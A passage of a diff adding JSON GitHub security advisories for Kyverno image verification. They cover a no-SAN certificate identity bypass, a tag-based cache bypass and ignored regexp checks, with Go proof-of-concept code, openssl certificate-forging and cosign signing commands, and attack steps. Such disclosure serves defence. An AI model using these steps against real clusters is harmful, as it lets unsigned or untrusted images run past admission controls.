+    },
+    {
+        "ghsa_id":  "GHSA-fcfr-fr8g-qjqv",
+        "cve_id":  null,
+        "url":  "https://api.github.com/repos/kyverno/kyverno/security-advisories/GHSA-fcfr-fr8g-qjqv",
+        "html_url":  "https://github.com/kyverno/kyverno/security/advisories/GHSA-fcfr-fr8g-qjqv",
+        "summary":  "cosign identity check (subject / subjectRegExp) is skipped when the signing cert has no SAN",
+        "description":  "### Summary\r\nIf a Kyverno verifyImages rule pins an image signer by identity (subject or subjectRegExp) and the signing certificate happens to carry no Subject Alternative Name, the subject check is skipped entirely and the image is admitted. The issuer check still runs, so this isn\u0027t a total no-op, but the identity half of the pin silently passes for any cert with an empty SAN.\r\n\r\nI want to be upfront that this is a residual of CVE-2025-29778 / GHSA-46mp-8w32-6g94. That fix added subjectRegExp/issuerRegExp handling, but it placed the whole subject-matching block inside a len(sans) \u003e 0 guard, so a cert with zero SANs walks straight past it. Different root cause than the original (missing-SAN skip vs an ignored regexp), same private-PKI threat model.\r\n\r\n### Where it is\r\npkg/image/verifiers/cpol/cosign/cosign.go, in matchCertificateData. This runs on every classic-engine cosign attestor via matchSignatures -\u003e VerifySignature (verifier.go:73).\r\n\r\nThe relevant shape (around line 446):\r\n\r\n```go\r\nif subject != \"\" || subjectRegExp != \"\" {\r\n    if sans := cryptoutils.GetSubjectAlternateNames(cert); len(sans) \u003e 0 {\r\n        // ... compare subject/subjectRegExp against sans ...\r\n        if !subjectMatched {\r\n            return err   // \"subject mismatch\"\r\n        }\r\n    }\r\n}\r\n```\r\n\r\nThe return err for a subject mismatch is only reachable when len(sans) \u003e 0. When the cert has no SAN, the inner block is skipped and control falls through with no error, so a required subject or subjectRegExp is never enforced. Note the asymmetry: the issuer side is checked through matchExtensions against the cert\u0027s Fulcio OID extension regardless, so only the SAN-based subject pin has this hole.\r\n\r\n### Who can hit it\r\nNot the default public-Fulcio keyless path. Public Fulcio always issues SAN certs and cosign\u0027s chain check binds to Fulcio, so an attacker can\u0027t just present a home-made cert there.\r\n\r\nThe reachable case is the exact scenario CVE-2025-29778 was about: an attestor configured with a custom or private trust root (keyless.roots, i.e. a private Fulcio or a corporate CA). If an attacker can get a leaf from that trusted root, they:\r\n\r\n1. leave the SAN extension off the cert,\r\n2. 2. set the Fulcio issuer OID (1.3.6.1.4.1.57264.1.8) to whatever value issuerRegExp expects, so the issuer check still passes,\r\n3. 3. sign their malicious image with it.\r\nThe verifyImages rule pins, say, subject https://github.com/trusted-org/trusted-repo/.github/workflows/release.yml@refs/heads/main, but because the leaf has no SAN, that pin is skipped and the image is admitted.\r\n\r\n### Proof of concept\r\nTwo ways to see it. The first is a self-contained program that reproduces the exact guard against a real no-SAN certificate, so you can run it with nothing but the Go toolchain. The second is the in-tree test I actually used.\r\n\r\n**PoC 1 - standalone, stdlib only.** Save as poc/main.go and go run .:\r\n\r\n```go\r\npackage main\r\n\r\nimport (\r\n    \"crypto/ecdsa\"\r\n    \"crypto/elliptic\"\r\n    \"crypto/rand\"\r\n    \"crypto/x509\"\r\n    \"crypto/x509/pkix\"\r\n    \"encoding/asn1\"\r\n    \"fmt\"\r\n    \"math/big\"\r\n    \"net/url\"\r\n    \"time\"\r\n)\r\n\r\n// The Fulcio \"issuer v2\" OID that Kyverno\u0027s matchExtensions checks. We set it\r\n// so the issuer half of the pin still passes and only the SAN gap is in play.\r\nvar oidFulcioIssuerV2 = asn1.ObjectIdentifier{1, 3, 6, 1, 4, 1, 57264, 1, 8}\r\n\r\n// Mirror of sigstore\u0027s cryptoutils.GetSubjectAlternateNames: it collects the\r\n// cert\u0027s DNS, email, URI and IP SANs.\r\nfunc getSANs(c *x509.Certificate) []string {\r\n    var out []string\r\n    out = append(out, c.DNSNames...)\r\n    out = append(out, c.EmailAddresses...)\r\n    for _, u := range c.URIs {\r\n        out = append(out, u.String())\r\n    }\r\n    for _, ip := range c.IPAddresses {\r\n        out = append(out, ip.String())\r\n    }\r\n    return out\r\n}\r\n\r\n// A faithful copy of the vulnerable subject-check block from\r\n// pkg/image/verifiers/cpol/cosign/cosign.go (matchCertificateData ~line 446).\r\n// requiredSubject is the identity the policy pins.\r\nfunc subjectCheck(cert *x509.Certificate, requiredSubject string) error {\r\n    if requiredSubject != \"\" {\r\n        if sans := getSANs(cert); len(sans) \u003e 0 {\r\n            matched := false\r\n            for _, s := range sans {\r\n                if s == requiredSubject {\r\n                    matched = true\r\n                }\r\n            }\r\n            if !matched {\r\n                return fmt.Errorf(\"subject mismatch: %q not in %v\", requiredSubject, sans)\r\n            }\r\n        }\r\n        // BUG: when len(sans) == 0 we fall out of here with no error.\r\n    }\r\n    return nil\r\n}\r\n\r\nfunc makeLeaf(withSAN bool) *x509.Certificate {\r\n    priv, _ := ecdsa.GenerateKey(elliptic.P256(), rand.Reader)\r\n    tmpl := \u0026x509.Certificate{\r\n        SerialNumber: big.NewInt(1),\r\n        Subject:      pkix.Name{CommonName: \"attacker\"},\r\n        NotBefore:    time.Now().Add(-time.Hour),\r\n        NotAfter:     time.Now().Add(time.Hour),\r\n        ExtraExtensions: []pkix.Extension{\r\n            {Id: oidFulcioIssuerV2, Value: []byte(\"https://token.actions.githubusercontent.com\")},\r\n        },\r\n    }\r\n    if withSAN {\r\n        u, _ := url.Parse(\"https://github.com/someone-else/other/.github/workflows/x.yml@refs/heads/main\")\r\n        tmpl.URIs = []*url.URL{u}\r\n    }\r\n    der, _ := x509.CreateCertificate(rand.Reader, tmpl, tmpl, \u0026priv.PublicKey, priv)\r\n    cert, _ := x509.ParseCertificate(der)\r\n    return cert\r\n}\r\n\r\nfunc main() {\r\n    required := \"https://github.com/trusted-org/trusted-repo/.github/workflows/release.yml@refs/heads/main\"\r\n\r\n    // Control: a cert whose SAN doesn\u0027t match is correctly rejected.\r\n    wrong := makeLeaf(true)\r\n    fmt.Printf(\"cert WITH a non-matching SAN -\u003e %v (expected: rejected)\\n\", subjectCheck(wrong, required))\r\n\r\n    // Bug: a cert with no SAN slips past the required subject.\r\n    noSan := makeLeaf(false)\r\n    err := subjectCheck(noSan, required)\r\n    if err == nil {\r\n        fmt.Printf(\"cert with NO SAN         -\u003e nil  (FAIL-OPEN: required subject never checked)\\n\")\r\n    } else {\r\n        fmt.Printf(\"cert with NO SAN         -\u003e %v\\n\", err)\r\n    }\r\n}\r\n```\r\n\r\nOutput:\r\n\r\n```\r\ncert WITH a non-matching SAN -\u003e subject mismatch: \"https://github.com/trusted-org/...\" not in [https://github.com/someone-else/...] (expected: rejected)\r\ncert with NO SAN         -\u003e nil  (FAIL-OPEN: required subject never checked)\r\n```\r\n\r\nPoC 2 - in-tree test I ran against the real matchCertificateData. Drop a test in pkg/image/verifiers/cpol/cosign that builds the same two certs and calls matchCertificateData with a required subject. Run:\r\n\r\n```\r\nGOFLAGS=-mod=mod go test ./pkg/image/verifiers/cpol/cosign/ -run TestSubjectFailOpenOnEmptySAN\r\n```\r\n\r\nControl (cert with a non-matching SAN) returns the \"subject mismatch\" error. The no-SAN cert returns nil for both a required subject and a required subjectRegExp, i.e. the required identity is silently skipped.\r\n\r\nIf you want the fully wired admission-controller repro: stand up Kyverno with a ClusterPolicy verifyImages rule using a private keyless root and a subject pin, push an image signed by a no-SAN leaf from that root (issuer OID set), and admission passes even though the signer identity doesn\u0027t match the pin.\r\n\r\n### Suggested fix\r\nTake the subject match out from under the len(sans) \u003e 0 guard so that zero SANs is a mismatch, not a skip:\r\n\r\n```go\r\nsans := cryptoutils.GetSubjectAlternateNames(cert)\r\nsubjectMatched := false\r\nif subject != \"\" {\r\n    for _, s := range sans {\r\n        if wildcard.Match(subject, s) {\r\n            subjectMatched = true\r\n        }\r\n    }\r\n}\r\nif subjectRegExp != \"\" {\r\n    if re, err := regexp.Compile(subjectRegExp); err == nil {\r\n        for _, s := range sans {\r\n            if re.MatchString(s) {\r\n                subjectMatched = true\r\n            }\r\n        }\r\n    }\r\n}\r\nif (subject != \"\" || subjectRegExp != \"\") \u0026\u0026 !subjectMatched {\r\n    return fmt.Errorf(\"subject mismatch\")\r\n}\r\n```\r\n\r\nThat way a cert with no SAN can never satisfy a subject pin.\r\n\r\nWorth noting: the newer CEL ivpol verifier doesn\u0027t have this problem. It hands opts.Identities to upstream cosign (ivpol/cosign/opts.go:135-142), and cosign\u0027s verifyIdentities compares the required subject against the cert SAN and rejects an empty or absent SAN. It\u0027s only the classic cpol path that re-implements identity matching in matchCertificateData and fails open, so aligning cpol with that behavior closes it.\r\n\r\n### Why I don\u0027t think it\u0027s a duplicate\r\nCVE-2025-29778 / GHSA-46mp-8w32-6g94 was \"Kyverno ignores subjectRegExp and IssuerRegExp\", fixed by PR #12237 which added the regexp handling. That fix is present, but it added the new logic inside the same len(sans) \u003e 0 block, so the empty-SAN case bypasses both the old subject and the new subjectRegExp. I couldn\u0027t find any open issue or PR about the empty-SAN skip, and matchCertificateData has no in-flight changes touching this. A few things I checked and found solid, so you can rule them out: the digest binding (verifyImage returns the verified digest and the pod is pinned to it, no verify-to-admit gap), the notary path (binds via notation.Verify targetDesc), and the attestor count logic.\r\n\r\n### How I found it and a note on tooling\r\nI traced the classic cosign verifier\u0027s identity matching and noticed the subject block only runs when the cert has at least one SAN, while the issuer block runs unconditionally. I used AI assistance while investigating, but I built and ran the PoC above myself and confirmed the fail-before / fixed-after behavior. Happy to help with a fix PR once you\u0027ve triaged, and please loop me into the advisory (GitHub handle: arpitjain099).\r\n",
+        "severity":  "high",
+        "author":  null,
+        "publisher":  {
+                          "login":  "JimBugwadia",
+                          "id":  5489990,
+                          "node_id":  "MDQ6VXNlcjU0ODk5OTA=",
+                          "avatar_url":  "https://avatars.githubusercontent.com/u/5489990?v=4",
+                          "gravatar_id":  "",
+                          "url":  "https://api.github.com/users/JimBugwadia",
+                          "html_url":  "https://github.com/JimBugwadia",
+                          "followers_url":  "https://api.github.com/users/JimBugwadia/followers",
+                          "following_url":  "https://api.github.com/users/JimBugwadia/following{/other_user}",
+                          "gists_url":  "https://api.github.com/users/JimBugwadia/gists{/gist_id}",
+                          "starred_url":  "https://api.github.com/users/JimBugwadia/starred{/owner}{/repo}",
+                          "subscriptions_url":  "https://api.github.com/users/JimBugwadia/subscriptions",
+                          "organizations_url":  "https://api.github.com/users/JimBugwadia/orgs",
+                          "repos_url":  "https://api.github.com/users/JimBugwadia/repos",
+                          "events_url":  "https://api.github.com/users/JimBugwadia/events{/privacy}",
+                          "received_events_url":  "https://api.github.com/users/JimBugwadia/received_events",
+                          "type":  "User",
+                          "user_view_type":  "public",
+                          "site_admin":  false
+                      },
+        "identifiers":  [
+                            {
+                                "value":  "GHSA-fcfr-fr8g-qjqv",
+                                "type":  "GHSA"
+                            }
+                        ],
+        "state":  "published",
+        "created_at":  null,
+        "updated_at":  "2026-10-21T15:56:19Z",
+        "published_at":  "2026-10-21T15:56:19Z",
+        "closed_at":  null,
+        "withdrawn_at":  null,
+        "submission":  null,
+        "vulnerabilities":  [
+                                {
+                                    "package":  {
+                                                    "ecosystem":  "go",
+                                                    "name":  "github.com/kyverno/kyverno"
+                                                },
+                                    "vulnerable_version_range":  "\u003c= 1.19.1 ",
+                                    "patched_versions":  "1.19.2",
+                                    "vulnerable_functions":  [
+
+                                                             ]
+                                }
+                            ],
+        "cvss_severities":  {
+                                "cvss_v3":  {
+                                                "vector_string":  "CVSS:3.1/AV:N/AC:H/PR:L/UI:N/S:C/C:L/I:H/A:L",
+                                                "score":  7.7
+                                            },
+                                "cvss_v4":  {
+                                                "vector_string":  null,
+                                                "score":  null
+                                            }
+                            },
+        "cwes":  [
+                     {
+                         "cwe_id":  "CWE-295",
+                         "name":  "Improper Certificate Validation"
+                     },
+                     {
+                         "cwe_id":  "CWE-347",
+                         "name":  "Improper Verification of Cryptographic Signature"
+                     }
+                 ],
+        "cwe_ids":  [
+                        "CWE-295",
+                        "CWE-347"
+                    ],
+        "credits":  [
+                        {
+                            "login":  "arpitjain099",
+                            "type":  "reporter"
+                        },
+                        {
+                            "login":  "ria-labs-security",
+                            "type":  "reporter"
+                        }
+                    ],
+        "credits_detailed":  [
+                                 {
+                                     "user":  {
+                                                  "login":  "arpitjain099",
+                                                  "id":  3242828,
+                                                  "node_id":  "MDQ6VXNlcjMyNDI4Mjg=",
+                                                  "avatar_url":  "https://avatars.githubusercontent.com/u/3242828?v=4",
+                                                  "gravatar_id":  "",
+                                                  "url":  "https://api.github.com/users/arpitjain099",
+                                                  "html_url":  "https://github.com/arpitjain099",
+                                                  "followers_url":  "https://api.github.com/users/arpitjain099/followers",
+                                                  "following_url":  "https://api.github.com/users/arpitjain099/following{/other_user}",
+                                                  "gists_url":  "https://api.github.com/users/arpitjain099/gists{/gist_id}",
+                                                  "starred_url":  "https://api.github.com/users/arpitjain099/starred{/owner}{/repo}",
+                                                  "subscriptions_url":  "https://api.github.com/users/arpitjain099/subscriptions",
+                                                  "organizations_url":  "https://api.github.com/users/arpitjain099/orgs",
+                                                  "repos_url":  "https://api.github.com/users/arpitjain099/repos",
+                                                  "events_url":  "https://api.github.com/users/arpitjain099/events{/privacy}",
+                                                  "received_events_url":  "https://api.github.com/users/arpitjain099/received_events",
+                                                  "type":  "User",
+                                                  "user_view_type":  "public",
+                                                  "site_admin":  false
+                                              },
+                                     "type":  "reporter",
+                                     "state":  "accepted"
+                                 },
+                                 {
+                                     "user":  {
+                                                  "login":  "ria-labs-security",
+                                                  "id":  324786031,
+                                                  "node_id":  "U_kgDOE1vXbw",
+                                                  "avatar_url":  "https://avatars.githubusercontent.com/u/324786031?v=4",
+                                                  "gravatar_id":  "",
+                                                  "url":  "https://api.github.com/users/ria-labs-security",
+                                                  "html_url":  "https://github.com/ria-labs-security",
+                                                  "followers_url":  "https://api.github.com/users/ria-labs-security/followers",
+                                                  "following_url":  "https://api.github.com/users/ria-labs-security/following{/other_user}",
+                                                  "gists_url":  "https://api.github.com/users/ria-labs-security/gists{/gist_id}",
+                                                  "starred_url":  "https://api.github.com/users/ria-labs-security/starred{/owner}{/repo}",
+                                                  "subscriptions_url":  "https://api.github.com/users/ria-labs-security/subscriptions",
+                                                  "organizations_url":  "https://api.github.com/users/ria-labs-security/orgs",
+                                                  "repos_url":  "https://api.github.com/users/ria-labs-security/repos",
+                                                  "events_url":  "https://api.github.com/users/ria-labs-security/events{/privacy}",
+                                                  "received_events_url":  "https://api.github.com/users/ria-labs-security/received_events",
+                                                  "type":  "User",
+                                                  "user_view_type":  "public",
+                                                  "site_admin":  false
+                                              },
+                                     "type":  "reporter",
+                                     "state":  "accepted"
+                                 }
+                             ],
+        "collaborating_users":  null,
+        "collaborating_teams":  null,
+        "private_fork":  null,
+        "comments":  1,
+        "cvss":  {
+                     "vector_string":  "CVSS:3.1/AV:N/AC:H/PR:L/UI:N/S:C/C:L/I:H/A:L",
+                     "score":  7.7
+                 }
+    },
+    {
+        "ghsa_id":  "GHSA-2r43-6962-xcw5",
+        "cve_id":  null,
+        "url":  "https://api.github.com/repos/kyverno/kyverno/security-advisories/GHSA-2r43-6962-xcw5",
+        "html_url":  "https://github.com/kyverno/kyverno/security/advisories/GHSA-2r43-6962-xcw5",
+        "summary":  "[CRITICAL 9.1] kyverno verifyimages caches prior verification results using a cache key that includes the image reference string (for example, a tag) but does not bind the cache",
+        "description":  "kyverno verifyimages caches prior verification results using a cache key that includes the image reference string (for example, a tag) but does not bind the cache entry to an immutable, verified digest. on a cache hit, `(*ImageVerifier).Verify` returns a pass response without re-running signature or attestation verification, and then `mutateDigest` can resolve the current digest for the tag and patch it into the admitted resource. this enables a verify a / run b chain: verify a signed digest for a tag once (warming the cache), then move the tag to a different digest and have admission succeed from cache while pinning the new digest.\r\n\r\n## Severity\r\n\r\ncritical\r\n\r\njustification: this is an admission-time integrity bypass: an attacker who can reference a tag in a workload and can move that tag in a registry can potentially cause kyverno to admit and pin an unverified digest under a verifyimages policy.\r\n\r\ncvss v3.1: 9.1 (`CVSS:3.1/AV:N/AC:L/PR:L/UI:N/S:C/C:L/I:H/A:L`)\r\n\r\n# affected version\r\n\r\n- repository: https://github.com/kyverno/kyverno\r\n- commit: f63dda33d1057fea3f6759f1453206faea0aee91\r\n- file(s): https://github.com/kyverno/kyverno/blob/f63dda33d1057fea3f6759f1453206faea0aee91/pkg/engine/internal/imageverifier.go\r\n\r\n# details\r\n\r\nthe cache key is generated as:\r\n\r\n- policy uid + policy resourceVersion + ruleName + imageRef\r\n\r\nwhen `imageRef` is a tag (for example `ghcr.io/kyverno/test-verify-image:signed`), the cache entry does not encode any verified digest. on a cache hit, kyverno short-circuits verification with a pass response, and `mutateDigest` may still run afterwards. if the incoming image has no digest (tag-based reference), `mutateDigest` resolves the current digest for the tag and patches it into the workload, without re-verifying that digest.\r\n\r\ncallsite (cache short-circuit and mutateDigest after the cache decision): https://github.com/kyverno/kyverno/blob/f63dda33d1057fea3f6759f1453206faea0aee91/pkg/engine/internal/imageverifier.go#L179-L259\r\n\r\n## root cause\r\n\r\non cache hit, the code returns `RulePass(..., \"verified from cache\", ...)` without binding the cache entry to a verified digest. digest resolution and mutation happen after the cache decision and can fetch the current digest for a tag via `FetchImageDescriptor`, which is not tied to the previously verified content.\r\n\r\n## attack vector\r\n\r\n1. a cluster uses a verifyimages policy which matches an image tag (not a pinned digest) with `useCache: true` and the default image verification cache enabled.\r\n2. a benign signed image at `repo:tag` is admitted once, warming the cache entry for that policy uid/resourceVersion and ruleName.\r\n3. the attacker moves `repo:tag` to a different digest which does not satisfy the verifyimages trust policy.\r\n4. the attacker submits a workload referencing the same `repo:tag`; kyverno hits the warmed cache and returns pass without re-verifying, then patches in the current digest for the moved tag.\r\n\r\n## PoC\r\n\r\nthe included PoC is attached as `poc.zip`. it is an integration-style reproduction which executes kyvernoÔÇÖs real `(*ImageVerifier).Verify` logic at the pinned commit and writes `canonical.log` and `control.log`.\r\n\r\n### steps to reproduce\r\n\r\n1. unzip the attached `poc.zip`:\r\n\r\n\tunzip poc.zip -d poc\r\n\tcd poc\r\n\tmake verify\r\n\r\n2. review `canonical.log` (vulnerable path) and `control.log` (negative control).\r\n\r\nexpected markers:\r\n\r\n- `canonical.log` contains `[CALLSITE_HIT]` and `[PROOF_MARKER]`\r\n- `control.log` contains `[NC_MARKER]` and must not contain `[PROOF_MARKER]`\r\n\r\nexample lines (trimmed):\r\n\r\n- `[CALLSITE_HIT]: pkg/engine/internal/imageverifier.go: Verify(cache-hit) then handleMutateDigest(...)`\r\n- `[PROOF_MARKER]: cache hit returns pass without signature verification, then mutateDigest pins the current tag digest from FetchImageDescriptor`\r\n- `[NC_MARKER]: control run: no cache hit, verification executes and mutateDigest uses the signature-derived digest`\r\n\r\n## expected vs actual\r\n\r\n- expected: a cache hit for a tag should not allow admission and digest mutation for a different, unverified digest; either the cache should be keyed by immutable digest, or a cache hit should still enforce a digest binding check / re-verification.\r\n- actual: on cache hit, verification is skipped and the current tag digest can be resolved and patched, even though it is not bound to the previously verified digest.\r\n\r\n# impact\r\n\r\nintegrity policy bypass at the admission boundary: kyverno can accept and pin a digest which was not verified by the configured verifyimages policy, enabling unverified images to run in the cluster under policies that intend to enforce signed or attested provenance.\r\n\r\n# remediation\r\n\r\nbind cache entries to an immutable digest and only return pass on cache hit when the incoming digest matches the previously verified digest. for tag inputs, re-resolve to digest and verify that digest (or store the verified digest in the cache and compare before returning pass).\r\n\r\n[poc.zip](https://github.com/user-attachments/files/25698322/poc.zip)\r\n[PR_DESCRIPTION.md](https://github.com/user-attachments/files/25698323/PR_DESCRIPTION.md)\r\n[attack_scenario.md](https://github.com/user-attachments/files/25698324/attack_scenario.md)\r\n",
+        "severity":  "critical",
+        "author":  null,
+        "publisher":  {
+                          "login":  "JimBugwadia",
+                          "id":  5489990,
+                          "node_id":  "MDQ6VXNlcjU0ODk5OTA=",
+                          "avatar_url":  "https://avatars.githubusercontent.com/u/5489990?v=4",
+                          "gravatar_id":  "",
+                          "url":  "https://api.github.com/users/JimBugwadia",
+                          "html_url":  "https://github.com/JimBugwadia",
+                          "followers_url":  "https://api.github.com/users/JimBugwadia/followers",
+                          "following_url":  "https://api.github.com/users/JimBugwadia/following{/other_user}",
+                          "gists_url":  "https://api.github.com/users/JimBugwadia/gists{/gist_id}",
+                          "starred_url":  "https://api.github.com/users/JimBugwadia/starred{/owner}{/repo}",
+                          "subscriptions_url":  "https://api.github.com/users/JimBugwadia/subscriptions",
+                          "organizations_url":  "https://api.github.com/users/JimBugwadia/orgs",
+                          "repos_url":  "https://api.github.com/users/JimBugwadia/repos",
+                          "events_url":  "https://api.github.com/users/JimBugwadia/events{/privacy}",
+                          "received_events_url":  "https://api.github.com/users/JimBugwadia/received_events",
+                          "type":  "User",
+                          "user_view_type":  "public",
+                          "site_admin":  false
+                      },
+        "identifiers":  [
+                            {
+                                "value":  "GHSA-2r43-6962-xcw5",
+                                "type":  "GHSA"
+                            }
+                        ],
+        "state":  "published",
+        "created_at":  null,
+        "updated_at":  "2026-10-21T15:58:27Z",
+        "published_at":  "2026-10-21T15:58:27Z",
+        "closed_at":  null,
+        "withdrawn_at":  null,
+        "submission":  null,
+        "vulnerabilities":  [
+                                {
+                                    "package":  {
+                                                    "ecosystem":  "go",
+                                                    "name":  ""
+                                                },
+                                    "vulnerable_version_range":  "\u003e= 1.18.0 and \u003c= 1.19.1",
+                                    "patched_versions":  "1.19.2",
+                                    "vulnerable_functions":  [
+
+                                                             ]
+                                }
+                            ],
+        "cvss_severities":  {
+                                "cvss_v3":  {
+                                                "vector_string":  "CVSS:3.1/AV:N/AC:L/PR:L/UI:N/S:C/C:L/I:H/A:L",
+                                                "score":  9.1
+                                            },
+                                "cvss_v4":  {
+                                                "vector_string":  null,
+                                                "score":  null
+                                            }
+                            },
+        "cwes":  [
+                     {
+                         "cwe_id":  "CWE-367",
+                         "name":  "Time-of-check Time-of-use (TOCTOU) Race Condition"
+                     }
+                 ],
+        "cwe_ids":  [
+                        "CWE-367"
+                    ],
+        "credits":  [
+                        {
+                            "login":  "1seal",
+                            "type":  "reporter"
+                        }
+                    ],
+        "credits_detailed":  [
+                                 {
+                                     "user":  {
+                                                  "login":  "1seal",
+                                                  "id":  239602944,
+                                                  "node_id":  "U_kgDODkgNAA",
+                                                  "avatar_url":  "https://avatars.githubusercontent.com/u/239602944?v=4",
+                                                  "gravatar_id":  "",
+                                                  "url":  "https://api.github.com/users/1seal",
+                                                  "html_url":  "https://github.com/1seal",
+                                                  "followers_url":  "https://api.github.com/users/1seal/followers",
+                                                  "following_url":  "https://api.github.com/users/1seal/following{/other_user}",
+                                                  "gists_url":  "https://api.github.com/users/1seal/gists{/gist_id}",
+                                                  "starred_url":  "https://api.github.com/users/1seal/starred{/owner}{/repo}",
+                                                  "subscriptions_url":  "https://api.github.com/users/1seal/subscriptions",
+                                                  "organizations_url":  "https://api.github.com/users/1seal/orgs",
+                                                  "repos_url":  "https://api.github.com/users/1seal/repos",
+                                                  "events_url":  "https://api.github.com/users/1seal/events{/privacy}",
+                                                  "received_events_url":  "https://api.github.com/users/1seal/received_events",
+                                                  "type":  "User",
+                                                  "user_view_type":  "public",
+                                                  "site_admin":  false
+                                              },
+                                     "type":  "reporter",
+                                     "state":  "accepted"
+                                 }
+                             ],
+        "collaborating_users":  null,
+        "collaborating_teams":  null,
+        "private_fork":  null,
+        "comments":  2,
+        "cvss":  {
+                     "vector_string":  "CVSS:3.1/AV:N/AC:L/PR:L/UI:N/S:C/C:L/I:H/A:L",
+                     "score":  9.1
+                 }
+    },
+    {
+        "ghsa_id":  "GHSA-46mp-8w32-6g94",
+        "cve_id":  "CVE-2025-29778",
+        "url":  "https://api.github.com/repos/kyverno/kyverno/security-advisories/GHSA-46mp-8w32-6g94",
+        "html_url":  "https://github.com/kyverno/kyverno/security/advisories/GHSA-46mp-8w32-6g94",
+        "summary":  "Kyverno ignores subjectRegExp and IssuerRegExp",
+        "description":  "### Summary\r\nKyverno ignores subjectRegExp and IssuerRegExp while verifying artifact\u0027s sign with keyless mode. It allows the attacker to deploy kubernetes resources with the artifacts that were signed by unexpected certificate.\r\n\r\n### Details\r\nKyverno checks only subject and issuer fields when verifying an artifact\u0027s signature: https://github.com/Mohdcode/kyverno/blob/373f942ea9fa8b63140d0eb0e101b9a5f71033f3/pkg/cosign/cosign.go#L537. While there are subjectRegExp and issuerRegExp fields that can also be used for the defining expected subject and issue values. If the last ones are used then their values are not taken in count and there is no actually restriction for the certificate that was used for the image sign.\r\n\r\n\r\n### PoC\r\n\r\nFor the successful exploitation attacker needs:\r\n- Private key of any certificate in the certificate chain that trusted by cosign. It can be certificate that signed by company\u0027s self-signed Root CA if they are using their own PKI.\r\n- Access to container registry to push artifacts images \r\n- Availability to deploy malicious artifacts to the kubernetes cluster\r\n\r\n1. Generate certificate that will be used for the image signing with the oidcissuer url. That can be done with the Fulcio or manually by using openssl\r\n\r\n```\r\n# Create self-signed RootCA\r\nopenssl req -x509 -newkey rsa:4096 -keyout root-ca-key.pem -sha256 -noenc -days 9999 -subj \"/C=AA/L=Location/O=IT/OU=Security/CN=Root Certificate Authority\" -out root-ca.pem\r\n\r\n\r\n# Create request for the intermediate certificate\r\nopenssl req -noenc -newkey rsa:4096 -keyout intermediate-ca-key.pem -addext \"subjectKeyIdentifier = hash\" -addext \"keyUsage = critical,keyCertSign\" -addext \"basicConstraints = critical,CA:TRUE,pathlen:2\" -subj \"/C=AA/L=Location/O=IT/OU=Security/CN=Intermediate Certificate Authority\" -out intermediate-ca.csr\r\n\r\n# Issue intermediate cert with RootCA\r\nopenssl x509 -req -days 9999 -sha256 -in intermediate-ca.csr -CA root-ca.pem -CAkey root-ca-key.pem -copy_extensions copy -out intermediate-ca.pem\r\n\r\n# OID_1_1 is the hexadecimal representation of the oidcissuer url\r\nOID_1_1=$(echo -n \"https://me.net\" | xxd -p -u)\r\n\r\n# Create request for the leaf certificate\r\nopenssl req -noenc -newkey rsa:4096 -keyout my-key.pem -addext \"subjectKeyIdentifier = hash\" -addext \"basicConstraints = critical,CA:FALSE\" -addext \"keyUsage = critical,digitalSignature\" -addext \"subjectAltName = email:me@me.net\" -addext \"1.3.6.1.4.1.57264.1.1 = DER:${OID_1_1}\" -addext \"1.3.6.1.4.1.57264.1.8 = ASN1:UTF8String:https://me.net\" -subj \"/C=AA/L=Location/O=IT/OU=Security/CN=My Cosign Certificate\" -out my-cert.csr\r\n\r\n# Issue leaf cert with Intermediate CA\r\nopenssl x509 -req -in my-cert.csr -CA intermediate-ca.pem -CAkey intermediate-ca-key.pem -copy_extensions copy -days 9999 -sha256 -out my-cert.pem\r\n\r\n# Generate certificates chain\r\ncat intermediate-ca.pem root-ca.pem \u003e cert-chain.pem\r\n```\r\n\r\n2. Build and push container image\r\n2. Import key and sign the image with the generated certificate\r\n```\r\nCOSIGN_PASSWORD=\"\" cosign import-key-pair --key my-key.pem --output-key-prefix=import-my-key\r\nCOSIGN_PASSWORD=\"\" cosign sign $IMAGE_WITH_HASH --tlog-upload=false --cert my-cert.pem --cert-chain cert-chain.pem --key import-my-key.key\r\n```\r\n\r\n3. Add ClusterPolicy for the Kyverno with the wrong subject and issuer regexp. Adding (Fulcio) Root CA as secret and using it in policy is optional only if cosign cannot trust it:\r\n```\r\napiVersion: kyverno.io/v1\r\nkind: ClusterPolicy\r\nmetadata:\r\n  name: check-image-keyless\r\nspec:\r\n  validationFailureAction: Enforce\r\n  webhookTimeoutSeconds: 30\r\n  rules:\r\n    - name: check-image-keyless\r\n      match:\r\n        any:\r\n        - resources:\r\n            kinds:\r\n              - Pod\r\n      context:\r\n        - name: encodedCert\r\n          apiCall:\r\n            urlPath: \"/api/v1/namespaces/kyverno/secrets/fulcio-ca\"\r\n            method: GET\r\n            jmesPath: \"data.\\\"fulcio-ca.pem\\\"\"\r\n        - name: root\r\n          variable:\r\n            jmesPath: \"base64_decode(encodedCert)\"\r\n      verifyImages:\r\n      - imageReferences:\r\n        - \"\u003cIMAGE_REGEXP\u003e\"\r\n        attestors:\r\n        - entries:\r\n          - keyless:\r\n              subjectRegExp: https://ivalid\r\n              issuerRegExp: https://ivalid\r\n              roots: \"{{root}}\"\r\n              rekor:\r\n                url: \u003cURL_TO_REKOR\u003e\r\n                pubkey: |-\r\n                  -----BEGIN PUBLIC KEY-----\r\n                  ...\r\n                  -----END PUBLIC KEY-----\r\n              ctlog:\r\n                pubkey: |-\r\n                  -----BEGIN PUBLIC KEY-----\r\n                  ...\r\n                  -----END PUBLIC KEY-----\r\n```\r\n\r\n4. Deploy previously signed image\r\n```\r\napiVersion: apps/v1\r\nkind: Deployment\r\nmetadata:\r\n  labels:\r\n    app: image-sign\r\n  name: image-sign\r\n  namespace: default\r\nspec:\r\n  replicas: 2\r\n  selector:\r\n    matchLabels:\r\n      app: image-sign\r\n  strategy: {}\r\n  template:\r\n    metadata:\r\n      annotations:\r\n      labels:\r\n        app: image-sign\r\n    spec:\r\n      containers:\r\n        - image: \u003cYOUR_IMAGE\u003e\r\n          imagePullPolicy: Always\r\n          name: image-signing\r\n          ports:\r\n            - containerPort: 5000\r\n          resources:\r\n            requests:\r\n              memory: 500Mi\r\n              cpu: 0.1\r\n            limits:\r\n              memory: 2Gi\r\n              cpu: 0.2\r\n      restartPolicy: Always\r\nstatus: {}\r\n```\r\n\r\n5. The deployment with pods will be create successfully due to not checking subjectRegExp and issuerRegExp fields validation\r\n\r\n### Impact\r\nDeploying unauthorized kubernetes resources that can lead to full compromise of kubernetes cluster\r\n\r\n### P.S.\r\nProblem was discovered by me when testing image sign verifying with keyless signing: \r\nhttps://kubernetes.slack.com/archives/CLGR9BJU9/p1740136401365279?thread_ts=1740136401.365279\u0026cid=CLGR9BJU9. Then it was [verified](https://github.com/kyverno/policies/issues/1246) and 